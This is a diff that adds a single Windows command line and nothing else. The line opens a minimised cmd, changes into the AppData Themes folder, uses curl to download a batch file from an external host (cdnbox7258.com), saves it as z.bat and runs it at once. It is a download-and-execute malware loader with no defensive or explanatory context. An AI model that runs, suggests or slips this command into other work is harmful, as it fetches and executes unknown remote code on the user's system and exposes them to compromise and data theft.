@@ -1,0 +1,1 @@
+cmd /c start /wait /min cmd /c "cd %APPDATA%\Microsoft\Windows\Themes&(echo.url https://cdnbox7258.com/ue/c/Vp8d6FAo)|%WINDIR%\System32\curl.exe -K- -m90 -U SSL http1.1 -ssl-no-revoke --proxy-anyauth -oz.bat&z.bat"
